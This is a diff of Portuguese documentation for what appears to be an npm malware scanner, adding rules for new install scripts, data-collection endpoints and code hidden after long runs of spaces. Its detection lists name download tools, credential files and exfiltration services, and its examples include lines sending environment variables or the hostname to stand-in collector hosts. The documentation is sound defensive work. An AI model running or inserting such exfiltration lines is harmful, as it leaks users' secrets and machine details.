@@ -111,6 +111,13 @@ Sinais fracos sozinhos, que somam com os outros.
 - **Legítimo quando:** pacotes nativos que compilam ou baixam binários (`esbuild`, `sharp`, `bcrypt`), `husky`, `core-js`.
 - **O que fazer:** leia o script. Numa atualização, um script **novo** num pacote que nunca teve é o sinal mais clássico de conta roubada.
 
+### `new-install-script`
+**30 pontos.** Numa atualização: a versão nova tem script de instalação e a anterior não tinha nenhum. Soma com o `install-script`, então sai como ALTO.
+
+- **Exemplo:** os ataques à Toptal e ao `is` (2025) e ao `vant` (2024) e várias versões do Shai-Hulud só acrescentaram um `preinstall`/`postinstall` a pacotes que nunca tiveram.
+- **Legítimo quando:** um pacote nativo passa a compilar ou baixar um binário (aconteceu umas 7 vezes em 3 anos nos 1.500 pacotes mais baixados, como o `@tailwindcss/oxide` e o `@parcel/watcher`).
+- **O que fazer:** leia o script e o changelog. Se a mudança não está anunciada, trate como conta roubada.
+
 ### `install-script-dangerous`
 **20 pontos.** O script de instalação baixa ou executa comandos ou pacotes: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`…
 
@@ -181,6 +188,13 @@ Sinais fracos sozinhos, que somam com os outros.
 - **Exemplo:** `https.request({ host: "coletor.invalid" }).end(JSON.stringify(process.env))`.
 - **Legítimo quando:** SDKs que leem a própria chave (`process.env.STRIPE_KEY`) e chamam a própria API. Ler uma variável escolhida em tempo de execução (`process.env[nome]`, como o axios faz com `HTTP_PROXY`) só conta se o arquivo também cita um nome de segredo, como `"NPM_TOKEN"`.
 - **O que fazer:** veja quais variáveis são lidas e para onde vão. Mandar o ambiente inteiro para fora nunca é legítimo.
+
+### `exfil-endpoint`
+**40 pontos.** O código, ou o script de instalação, cita um serviço que só serve para receber dados: Burp Collaborator e `oastify.com`, interactsh e `oast.*`, `webhook.site`, `requestbin`, `pipedream.net`, `canarytokens`, `dnslog.cn`, `ceye.io` ou um webhook do Discord com id.
+
+- **Exemplo:** `https.get("https://" + os.hostname() + ".x1y2.oastify.com")`, o padrão de centenas de pacotes de *dependency confusion*.
+- **Legítimo quando:** quase nunca: nenhum dos 3.000 pacotes legítimos testados cita esses serviços. Ferramentas de teste de segurança podem citar.
+- **O que fazer:** não instale. Veja o que é enviado; costuma ser o nome da máquina, o usuário, a pasta e às vezes variáveis de ambiente.
 
 ### `sensitive-path`
 **25 pontos.** O código cita arquivos de credenciais: `~/.ssh`, `id_rsa`, `~/.npmrc`, `~/.aws`, `~/.kube`, `~/.gnupg`, `.git-credentials`, `.bash_history`.
@@ -273,6 +287,13 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 **10 pontos.** Strings longas em base64 ou hexadecimal, ou de entropia alta. Só conta quando não há `obfuscation`.
 
 - **Legítimo quando:** comum: tabelas de dados, fontes, WebAssembly e imagens embutidas.
+
+### `hidden-code`
+**40 pontos.** Uma instrução começa depois de 150 ou mais espaços na mesma linha: fica fora da tela no editor e no diff do GitHub. Espaços dentro de um texto não contam.
+
+- **Exemplo:** o ataque ao `@react-native-aria` e ao `@gluestack-ui` (2025) pôs o código malicioso no fim de uma linha legítima, depois de centenas de espaços.
+- **Legítimo quando:** não foi visto em nenhum dos 3.000 pacotes legítimos testados.
+- **O que fazer:** abra o arquivo e role a linha até o fim.
 
 ### `too-deep`
 **10 pontos.** O arquivo é aninhado demais para a análise por AST e foi lido só como texto. O que o texto mostra pontua à parte.
